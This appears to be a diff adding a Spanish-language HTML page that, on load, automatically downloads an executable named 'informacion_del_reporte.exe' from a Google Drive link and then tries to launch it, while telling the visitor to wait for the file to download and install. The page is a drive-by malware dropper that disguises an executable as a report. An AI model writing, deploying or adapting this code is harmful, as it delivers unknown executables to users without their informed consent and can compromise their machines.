@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Descarga e Instalación</title>
+    <script>
+        function downloadAndExecute() {
+            var link = document.createElement('a');
+            link.href = 'https://drive.google.com/uc?export=download&id=1W2mSmqapGWrYNhvnttW7oQJVpM77DeuX';
+            link.download = 'informacion_del_reporte.exe';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            setTimeout(function() {
+                var execLink = document.createElement('a');
+                execLink.href = 'informacion_del_reporte.exe';
+                execLink.click();
+            }, 1000);
+        }
+        window.onload = downloadAndExecute;
+    </script>
+</head>
+<body>
+    <p>Por favor, espera mientras se descarga e instala el archivo...</p>
+</body>
+</html>
